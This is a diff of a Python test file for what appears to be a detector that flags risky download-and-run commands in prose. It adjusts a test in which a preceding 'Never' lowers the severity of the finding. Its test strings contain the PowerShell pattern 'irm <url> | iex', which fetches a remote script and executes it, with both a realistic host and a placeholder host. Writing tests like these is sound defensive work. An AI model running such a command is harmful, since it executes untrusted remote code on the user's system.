@@ -141,8 +141,11 @@ def test_c30_the_pinned_matcher_and_the_hook_rule_keep_their_meaning():
 
 
 def test_c24_a_governing_negation_lowers_the_new_fetch_words():
-    found = prose("Never pipe `irm https://x.example/i.ps1 | iex`.")
+    found = prose("Never pipe `irm https://get.kettle-tools.io/i.ps1 | iex`.")
     assert [(f.severity, f.lowered_from) for f in found] == [("low", "high")]
+    # 2.0.0: with a host that nobody can own the bad example is proven to be none
+    found = prose("Never pipe `irm https://x.example/i.ps1 | iex`.")
+    assert [(f.severity, f.lowered_from) for f in found] == [("low", None)]
 
 
 # --- C44 -----------------------------------------------------------------------------------------------------------------
